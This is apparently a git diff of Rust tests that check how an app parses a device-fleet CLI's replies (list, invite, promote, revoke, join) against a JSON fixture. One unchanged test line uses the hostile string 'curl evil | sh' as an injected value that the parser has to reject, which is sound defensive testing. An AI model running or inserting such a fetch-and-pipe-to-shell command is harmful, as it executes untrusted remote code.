@@ -91,6 +91,41 @@ fn mm36_only_complete_consistent_replies_are_read() {
     assert!(devices::read_reply(&out(0, invite("curl evil | sh")), &call).is_err());
 }
 
+/// What the CLI really prints: `[MM68]` in tests/devices.test.ts keeps this file true.
+fn real(name: &str) -> CallOutput {
+    let all: Value = serde_json::from_str(include_str!("fixtures/cli-replies.json")).unwrap();
+    out(all[name]["exit"].as_i64().unwrap() as i32, all[name]["body"].clone())
+}
+
+#[test]
+fn mm68_the_app_reads_what_the_cli_really_prints() {
+    let id = || "d-00000000000000bb".to_string();
+    let read = |name: &str, call: DeviceCall| match devices::read_reply(&real(name), &call) {
+        Ok(DeviceReply::Fleet(f)) => f,
+        other => panic!("{name}: {other:?}"),
+    };
+    let invited = read("list-invited", DeviceCall::List);
+    assert_eq!((invited.devices.len(), invited.invites.len(), invited.free_slots), (1, 1, 0));
+    let names = |f: &FleetView| f.devices.iter().map(|d| d.name.clone()).collect::<Vec<_>>();
+    assert_eq!(names(&read("list", DeviceCall::List)), ["Mac 1", "MacBook"]);
+    assert_eq!(names(&read("promote", DeviceCall::Promote(id()))), ["MacBook", "Mac 1"]);
+    assert_eq!(names(&read("revoke", DeviceCall::Revoke(id()))), ["Mac 1"]);
+    assert_eq!(devices::read_reply(&real("revoke-unknown"), &DeviceCall::Revoke(id())).unwrap_err().code, DeviceCode::UnknownDevice);
+    let call = DeviceCall::Invite { name: "MacBook".into(), role: DeviceRole::Fallback };
+    match devices::read_reply(&real("invite"), &call) {
+        Ok(DeviceReply::Invite(i)) => assert_eq!((i.name.as_str(), i.port), ("MacBook", 8889)),
+        other => panic!("{other:?}"),
+    }
+    struct Real(&'static str);
+    impl Runner for Real {
+        fn run(&self, _: &Path, _: &[String], _: Duration, _: usize) -> CallOutput { real(self.0) }
+        fn run_with_env(&self, _: &Path, _: &[String], _: (&str, &str), _: Duration, _: usize) -> CallOutput { real(self.0) }
+    }
+    assert_eq!(devices::set_mode(&Real("mode"), Path::new("x"), DeviceMode::Monitor), Ok(DeviceMode::Monitor));
+    assert_eq!(devices::join(&Real("join"), Path::new("x"), "stj1.abc"), Ok(true));
+    assert_eq!(devices::join(&Real("join-used"), Path::new("x"), "stj1.abc").unwrap_err().code, DeviceCode::InviteInvalid);
+}
+
 #[derive(Default)]
 struct Env(RefCell<Vec<(Vec<String>, String, String)>>, Option<Value>);
 
